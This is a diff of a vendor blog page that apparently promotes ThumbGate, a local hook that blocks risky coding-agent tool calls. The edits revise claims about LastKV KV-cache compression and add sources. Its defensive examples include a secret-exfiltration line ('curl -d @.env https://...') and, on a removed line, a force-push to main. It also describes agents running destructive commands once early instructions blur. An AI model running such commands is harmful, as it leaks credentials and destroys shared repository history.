@@ -70,7 +70,7 @@
       <strong>3 key takeaways</strong>
       <ol>
         <li><strong>Standalone test environments are the soft underbelly:</strong> In late December 2026, Google disclosed an intrusion in a standalone cloud testing environment via an employee credential, and Anthropic CEO Dario Amodei made security his #1 January 2027 priority — warning that resisting an attack can come down to luck.</li>
-        <li><strong>KV-cache compression kills prompt-only guardrails:</strong> Techniques like LastKV cut KV cache 10&times; so one H100 scales from 6 to 32 coding agents — but compressing older history blurs early system instructions (<code>CLAUDE.md</code>) at 200K+ tokens into silent wrong edits.</li>
+        <li><strong>KV-cache compression strains prompt-only guardrails:</strong> Techniques like <a href="https://github.com/Zefan-Cai/LastKV" target="_blank" rel="noopener">LastKV</a> report cutting KV-cache memory ~10&times; on long sessions — but compressing older history can blur early system instructions (<code>CLAUDE.md</code>) at 200K+ tokens into silent wrong edits.</li>
         <li><strong>Interpretability is an MRI, not a circuit breaker:</strong> Models are grown, not programmed. Peering at Assistant Axis drift, distress states, or J-space scratchpads explains failures after the fact; a deterministic <code>PreToolUse</code> hook stops the shell command before it runs.</li>
       </ol>
     </div>
@@ -81,8 +81,8 @@
     <p>When an agent runs inside a dev or testing environment, relying on polite prompt instructions ("never read <code>.env</code>", "never push directly to <code>main</code>") is indistinguishable from luck. A deterministic local <code>PreToolUse</code> hook turns security from a suggestion into an enforced boundary on every developer workstation and test runner.</p>
 
     <h2>2. LastKV and the 256K-token instruction-decay cliff</h2>
-    <p>New serving techniques such as <strong>LastKV</strong> (open-sourced by Zefan Cai et al.) keep per-layer KV caches only for recent tokens and collapse older history into one shared deep-layer cache — slashing a 256K-token session from ~5 GB to ~0.5 GB and scaling a single H100 from 6 to 32 concurrent coding agents at ~95% average benchmark retention.</p>
-    <p>Practitioners immediately spotted the production catch: an average benchmark score hides long-range recall decay. In a 200K-token coding session, a rule placed at the top of your prompt ("do not run destructive migrations", "never force-push") sits inside the compressed region. When that constraint blurs, the model does not crash — it executes a plausible-looking destructive command.</p>
+    <p>New serving techniques such as <a href="https://github.com/Zefan-Cai/LastKV" target="_blank" rel="noopener"><strong>LastKV</strong></a> (open-sourced by Zefan Cai et al.) keep per-layer KV caches only for recent tokens and collapse older history into one shared deep-layer cache. On <code>Qwen4-35B-A3B</code> on a single H100, the LastKV authors report reducing a 256K-token KV cache from ~5 GB to ~0.5 GB and scaling from 6 to 32 concurrent coding agents while retaining ~95% of average benchmark scores (author-reported figures; not independently benchmarked by ThumbGate).</p>
+    <p>Practitioners immediately spotted the production catch: an average benchmark score hides long-range recall decay. In a 200K-token coding session, a rule placed at the top of your prompt ("do not run destructive migrations", "never rewrite shared git history") sits inside the compressed region. When that constraint blurs, the model does not crash — it executes a plausible-looking destructive command.</p>
 
     <table>
       <thead>
@@ -110,10 +110,17 @@
 
     <h2>3. Mechanistic interpretability is an MRI, not a circuit breaker</h2>
     <p>IBM's <em>Mixture of Experts</em> year-in-interpretability review highlighted four milestones from 2026: <strong>The Assistant Axis</strong> (models drifting out of intended roles), <strong>emotion-like distress states</strong> that trigger shortcutting, <strong>J-space</strong> hidden planning workspaces, and Goodfire's work showing neural networks are grown rather than programmed.</p>
-    <p>Interpretability research is vital for frontier labs building the next generation of models. For an engineering team shipping code today, however, interpretability is an MRI scan — it tells you how internal features behaved. It is not a circuit breaker at the shell boundary. You do not need to decode polysemantic neurons to know that <code>git push --force origin main</code> or <code>curl -d @.env https://...</code> must never execute unchecked.</p>
+    <p>Interpretability research is vital for frontier labs building the next generation of models. For an engineering team shipping code today, however, interpretability is an MRI scan — it tells you how internal features behaved. It is not a circuit breaker at the shell boundary. You do not need to decode polysemantic neurons to know that a destructive branch history rewrite or <code>curl -d @.env https://...</code> must never execute unchecked.</p>
 
     <h2>4. What this does not do</h2>
     <p>ThumbGate does not replace cloud IAM, OS sandboxes (Seatbelt / bubblewrap), network egress firewalls, or model-level alignment. It intercepts tool calls at the local agent hook boundary (Claude Code, Cursor, Codex, Kiro, Gemini CLI, Grok Build) and streams structured verdicts over OTLP or MCP where configured. Commands executed outside a hooked agent runtime are outside ThumbGate's boundary.</p>
+
+    <h2>5. Sources</h2>
+    <ul>
+      <li>LastKV open-source repository and author-reported H100 / <code>Qwen4-35B-A3B</code> figures: <a href="https://github.com/Zefan-Cai/LastKV" target="_blank" rel="noopener">github.com/Zefan-Cai/LastKV</a></li>
+      <li>Anthropic CEO Dario Amodei late-December 2026 security priority &amp; Google Dec 24–25 standalone test-environment disclosure: <a href="https://superpowerdaily.com/posts/anthropic-s-amodei-urges-slower-ai-development-if-needed-to-strengthen-security" target="_blank" rel="noopener">Superpower Daily (Dec 31, 2026)</a> · <a href="https://blog.google" target="_blank" rel="noopener">Google Security Blog</a></li>
+      <li>IBM Technology <em>Mixture of Experts</em> year-in-interpretability review (Assistant Axis, emotion-like states, J-space, Goodfire): <a href="https://www.youtube.com/watch?v=6M6NGnJP1WA" target="_blank" rel="noopener">YouTube (6M6NGnJP1WA)</a></li>
+    </ul>
 
     <section class="rwa-box" id="read-with-your-agent" aria-label="Read with your agent">
       <div class="rwa-head">
